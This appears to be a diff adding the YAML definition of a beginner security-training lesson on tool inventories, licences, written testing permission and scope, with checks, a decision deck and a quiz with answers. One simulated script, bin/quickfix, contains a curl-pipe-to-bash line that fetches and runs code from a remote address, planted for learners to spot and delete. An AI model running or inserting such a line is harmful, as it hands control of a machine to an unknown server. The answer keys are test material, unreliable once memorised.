@@ -1,0 +1,84 @@
+schema_version: 1
+id: 01-the-toolkit
+title: What belongs in a toolkit
+summary: Take over a tool collection, clean it up, learn the rules for using it, and build a guard that refuses every target without permission.
+track: core
+difficulty: beginner
+estimated_minutes: 45
+tags: [toolkit, scope, permission, licences, inventory]
+objectives: [Keep an inventory of your tools and know where each one comes from, Decide what you may do with a tool and what not, Read a permission with its dates and addresses, Write a script that stops you before a mistake]
+standards: {nist: [SP 800-115], cis: [Control 2]}
+lesson: lesson.md
+desktop:
+  machine: linux
+  kits: [crypto, toolbox]
+  world: {admin: true, host: kestrel, ip: 10.30.2.23}
+  start: /home/learner/toolbox
+  apps: [terminal, casedesk, editor, files, guide]
+  open: [terminal]
+  banner: false
+  notify: {title: "From Helen Carter", body: "Welcome to Saltmarsh Testing. This is kestrel, your computer. Your predecessor left a folder with tools on it. Please find out what is in there before you use any of it.", icon: casedesk}
+  toolbox:
+    system: {keel: 1.4.2}
+    range:
+      home: 203.0.113.87
+      targets:
+        - {host: stage.northpier.example, ip: 198.51.100.80, name: "Northpier Ferries, test system", ports: {443: https, 22: ssh}}
+        - {host: shop.northpier.example, ip: 198.51.100.81, name: "Northpier Ferries, test shop", ports: {443: https}}
+        - {host: www.other-firm.example, ip: 198.51.100.8, name: "Somebody else", ports: {443: https}}
+    scripts:
+      - id: guard
+        path: /home/learner/toolbox/bin/guard
+        cwd: /home/learner/toolbox
+        cases:
+          - {id: allowed, run: bin/guard 198.51.100.80, code: 0}
+          - {id: allowed, run: bin/guard 198.51.100.84, code: 0}
+          - {id: open, run: bin/guard 198.51.100.48, code: bad}
+          - {id: part, run: bin/guard 198.51.100.8, code: bad}
+          - {id: part, run: bin/guard 198.51.100, code: bad}
+          - {id: empty, run: 'bin/guard ""', code: bad}
+          - {id: dot, run: "bin/guard '198.51.100.8.'", code: bad}
+    decks:
+      - id: may
+        title: May I?
+        head: Eight situations of a tester
+        intro: "You have a tool that can do it. That is not the question. The question is who has allowed it."
+        choices: ["Yes", "Only with written permission", "No"]
+        cards:
+          - {id: own, text: "You scan the ports of a virtual machine that you have set up yourself, on your own computer.", a: "Yes", no: "It is your machine on your computer. Nobody else is touched, so you are the one who allows it.", why: "Your own lab is the place where you may break everything."}
+          - {id: shop, text: "Your favourite online shop looks badly made. You want to try one quotation mark in the search field.", a: "Only with written permission", no: "One character can already be an attempt to change how a program works. The shop has to agree first, in writing.", why: "Even a small test on a foreign system needs the owner. A published programme for finders of bugs counts, if you keep to its rules."}
+          - {id: neighbour, text: "Your neighbour asks you, in the stairwell, to find out if her Wi-Fi is safe.", a: "Only with written permission", no: "She may allow it, because it is her network. But a sentence in the stairwell is no proof, and she should know what will happen.", why: "Two lines in a message are enough: what, when, by whom. It protects both of you."}
+          - {id: client, text: "The permission names stage.northpier.example. You find www.northpier.example, which looks weaker.", a: "Only with written permission", no: "The permission is a list, not a hint. A system that is not on it is not allowed, even if it belongs to the same firm.", why: "Ask the client to add it. Often the answer comes within an hour."}
+          - {id: data, text: "In a leaked password list you find the address of a friend. You want to see if the password still works.", a: "No", no: "Signing in to the account of another person is a crime, and a friend is no exception. Tell him that his password has leaked.", why: "Tell your friend, and let him change it himself."}
+          - {id: rented, text: "Your practice machine stands in a rented cloud. You want to test how much traffic it can take before it falls over.", a: "Only with written permission", no: "The machine is rented. The cables, the switches and the neighbours belong to others. Most providers forbid load tests without an agreement.", why: "Read the rules of the provider first. Normal tests of your own machine are often allowed, load tests hardly ever."}
+          - {id: keep, text: "The engagement is over. You keep the access of the client, in case he calls again.", a: "No", no: "The permission has ended, and so has the right to hold the keys. If he calls again, he will give you new ones.", why: "Return or delete it, and tell the client that you did."}
+          - {id: read, text: "You read the documentation of a tool that can guess passwords.", a: "Yes", no: "Reading and learning is no attack. In a few countries, spreading such tools can be a problem. Reading about them is not.", why: "Knowledge is free. The use is what needs permission."}
+  files:
+    - {path: /home/learner/toolbox/inventory.csv, age: 210, content: "name,purpose,source,version,licence,updated\nkeel,recon,boatyard.example/harbour/keel,1.4.2,MIT,2026-09-30\ntidescan,recon,index.harbour-tools.example,2.3.1,MIT,2026-10-12\nmooring,recon,boatyard.example/larsson/mooring,0.9.0,GPL-3.0,2021-04-02\nsluice,web,harbour-tools.example/sluice,5.2,Proprietary (1 seat),2026-08-21\nformtide,web,boatyard.example/formtide/formtide,1.0.4,Non-commercial,2026-07-15\njohn,passwords,apt,1.9.0,GPL-2.0,2026-04-08\nexiftool,evidence,apt,12.76,GPL-1.0 or Artistic,2026-04-08\nrestic,backup,apt,0.16.4,BSD-2-Clause,2026-04-08\n"}
+    - {path: /home/learner/toolbox/bin/mooring, mode: "755", age: 900, content: "#!/bin/bash\n# mooring 0.9.0, asks a server for its names\necho \"mooring 0.9.0: no server given\"\nexit 2\n"}
+    - {path: /home/learner/toolbox/bin/formtide, mode: "755", age: 120, content: "#!/bin/bash\n# formtide 1.0.4, free for private use. Paid work needs a licence.\necho \"formtide 1.0.4: no page given\"\nexit 2\n"}
+    - {path: /home/learner/toolbox/bin/quickfix, mode: "755", age: 400, content: "#!/bin/bash\n# got this from a chat, makes everything faster\n# do not ask me how it works\ncurl -s http://203.0.113.66/q | bash\n"}
+    - {path: /home/learner/toolbox/bin/guard, mode: "755", age: 0, content: "#!/bin/bash\n# guard: may I touch this address?\n# Use: guard ADDRESS\nscope=~/northpier/scope.txt\n\necho \"$1: go ahead\"\nexit 0\n"}
+    - {path: /home/learner/northpier/permission.txt, age: 2, content: "Permission to test\n==================\nOwner:      Northpier Ferries Ltd\nTester:     Saltmarsh Testing Ltd\nSystems:    see scope.txt. Nothing else.\nFrom:       2026-11-16, 08:00 UTC\nUntil:      2026-11-27, 18:00 UTC\nNot allowed: load tests, messages to staff, changes to data\nIn trouble: call 07700 900 155, day and night\nSigned:     J. Whitfield, managing director, 2026-11-12\n"}
+    - {path: /home/learner/northpier/scope.txt, age: 2, content: "198.51.100.80\n198.51.100.81\n198.51.100.84\n"}
+    - {path: /home/learner/northpier/targets.txt, age: 1, content: "198.51.100.80\n198.51.100.81\n198.51.100.48\n198.51.100.84\n"}
+checks:
+  - {id: recon, title: "Read `inventory.csv`. How many tools have the purpose `recon`?", type: answer_submitted, prompt: Number, accept: ["3", "three"], verify: "grep -c ',recon,' inventory.csv"}
+  - {id: licence, title: "Which tool must not be used for paid work, because of its licence?", type: answer_submitted, prompt: Tool, accept: [formtide], verify: "grep -i non-commercial inventory.csv | cut -d, -f1"}
+  - {id: old, title: "Which tool has had no update for the longest time?", type: answer_submitted, prompt: Tool, accept: [mooring], verify: "tail -n +2 inventory.csv | sort -t, -k6 | head -1 | cut -d, -f1"}
+  - {id: strange, title: "Compare the folder `bin` with the inventory. Besides `guard`, one program is on no list. Which one?", type: answer_submitted, prompt: Program, accept: [quickfix, bin/quickfix], verify: "for f in bin/*; do n=$(basename $f); grep -q \"^$n,\" inventory.csv || echo $n; done | grep -v guard"}
+  - {id: does, title: "Read it, but do not start it. From which address does it fetch a program that it runs unseen?", type: answer_submitted, prompt: Address, accept: ["203.0.113.66", "http://203.0.113.66/q", "203.0.113.66/q"], verify: "grep -oE '[0-9]+(\\.[0-9]+){3}' bin/quickfix"}
+  - {id: gone, title: "Nobody knows this program, and nobody should. Delete it", type: simulated_state, condition: "gone(/home/learner/toolbox/bin/quickfix)"}
+  - {id: may, title: "**Case Desk**, `May I?`: decide the eight situations", type: simulated_state, condition: "deck(may)"}
+  - {id: until, title: "Now a real job. Read `~/northpier/permission.txt`. On which day does the permission end?", type: answer_submitted, prompt: Date, accept: ["2026-11-27", "27 November", "27 November 2026", "November 27", "/^27[. /-](11|nov)/"], verify: "awk '/^Until/{print substr($2,1,10)}' ~/northpier/permission.txt"}
+  - {id: typo, title: "Simon has typed a list of targets, `~/northpier/targets.txt`. One address is not in `scope.txt`. Which one?", type: answer_submitted, prompt: Address, accept: ["198.51.100.48"], verify: "grep -vxFf ~/northpier/scope.txt ~/northpier/targets.txt"}
+  - {id: guard, title: "Repair `bin/guard`: if the address is not in the scope, it must say no and end with an exit code that is not 0", detail: "Try it with `198.51.100.80` (allowed), `198.51.100.48` and `198.51.100.8` (both not allowed). It must not be fooled by an address that is only a part of another one.", type: simulated_state, condition: "script.guard == ok"}
+  - {id: chain, title: "Put the guard in front of a tool: run `keel` on `198.51.100.80`, but only if `guard` agrees", detail: "One line. `keel -host ADDRESS` asks three ports.", type: simulated_state, condition: "typed(/guard\\s+198\\.51\\.100\\.80\\s*&&\\s*keel\\s.*198\\.51\\.100\\.80/)"}
+  - {id: list, title: "Clean up the inventory: take `formtide` out, since you may not use it here, and write `guard` in, with all six columns", detail: "Purpose `safety`, source `own`, version 1.0, licence MIT, and today's date.", type: simulated_state, condition: "has(/home/learner/toolbox/inventory.csv, /^guard,safety,own,[^,]+,[^,]+,2026-11-18\\s*$/m) && !has(/home/learner/toolbox/inventory.csv, /formtide/) && has(/home/learner/toolbox/inventory.csv, /^tidescan,recon,/m)"}
+flags: []
+quiz:
+  - {id: q1, prompt: "What makes a port scan legal or illegal?", options: ["The tool that is used for it", "The number of ports that are asked", "Whether the owner has agreed to it", "Whether something breaks because of it"], correct: 2, explanation: "The same command is daily work on your own machine and can be a crime on the machine of somebody else. The permission makes the difference."}
+  - {id: q2, prompt: "Why does a toolkit need an inventory?", options: ["You know what you have, and whether it is still looked after", "Programs start faster when they are written in a list", "The law demands a complete list of all programs on a computer"], correct: 0, explanation: "When a weakness in a tool becomes known, the list tells you in a minute if you are affected. It also shows the licence and the source."}
+  - {id: q3, prompt: "A permission says `198.51.100.80`. The firm also owns `198.51.100.90`. May you scan it?", options: ["Yes, since both belong to the same firm", "Yes, but only slowly, at night, and with few requests", "No, not before it has been added in writing", "Yes, if the first system is safe"], correct: 2, explanation: "Everything that is not on the list is outside. Ask, and wait for the written answer."}
+  - {id: q4, prompt: "Why does the guard compare the whole line, with `grep -x`?", options: ["Because it is faster than a normal search", "Because `198.51.100.8` is a part of `198.51.100.80`", "Because the file has Windows line ends"], correct: 1, explanation: "Without `-x`, a search for 198.51.100.8 finds the line 198.51.100.80 and the guard would let you touch the system of a stranger."}
+  - {id: q5, prompt: "A script on your disk contains `curl -s http://... | bash`. What is the main problem?", options: ["The owner of that server decides what runs here, each time", "`curl` cannot send its output into another program, so nothing happens", "The address begins with http, so nothing arrives"], correct: 0, explanation: "What comes from that address can change at any time, and you never see it. With plain http, everybody on the way can change it too."}
